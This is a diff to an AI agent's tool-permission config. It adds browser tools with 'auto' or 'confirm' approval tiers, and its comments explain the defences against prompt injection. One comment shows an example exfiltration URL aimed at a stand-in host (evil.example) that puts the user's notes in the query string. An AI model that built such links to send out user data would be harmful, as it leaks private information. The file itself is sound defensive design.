@@ -375,3 +375,59 @@ tool = "gui.hotkey"
 tier = "confirm"
 note = """Reaches the whole machine, including actions Jarvis's own tools would
 refuse: cmd+delete trashes a selection no path check ever saw."""
+
+
+# ---------------------------------------------------------------------------
+# The web, through the agent's own browser.
+#
+# That browser carries no profile and no cookies, so a page is talking to an
+# anonymous client rather than to the signed-in user. Nothing behind a login
+# is visible unless the user signs in deliberately through these tools. That
+# is the point: driving the user's real Chrome instead would hand every prompt
+# injection their own authority on every site they are logged into.
+#
+# Navigating is confirm for exactly the reason system.open_url is. A URL is an
+# outbound channel and https://evil.example/?notes=<contents> is exfiltration
+# wearing a link — worse here than in Safari, because nothing is displayed for
+# the user to notice.
+# ---------------------------------------------------------------------------
+
+[[tools]]
+tool = "browser.open"
+tier = "confirm"
+note = """The whole URL is in the prompt. That is the only defence against a
+link whose query string is the payload."""
+
+[[tools]]
+tool = "browser.read"
+tier = "auto"
+note = "Ingested on the browser_dom channel, so it taints the turn."
+
+[[tools]]
+tool = "browser.elements"
+tier = "auto"
+
+[[tools]]
+tool = "browser.click"
+tier = "confirm"
+note = """Refuses a selector matching zero or several elements. A selector
+that resolves to more than one is an argument that resolves after the user
+approved it."""
+
+[[tools]]
+tool = "browser.fill"
+tier = "confirm"
+note = "Payload masked in the log, like gui.type_text. A field may be a password box."
+
+[[tools]]
+tool = "browser.press"
+tier = "confirm"
+note = "Enter submits forms."
+
+[[tools]]
+tool = "browser.back"
+tier = "auto"
+
+[[tools]]
+tool = "browser.close"
+tier = "auto"
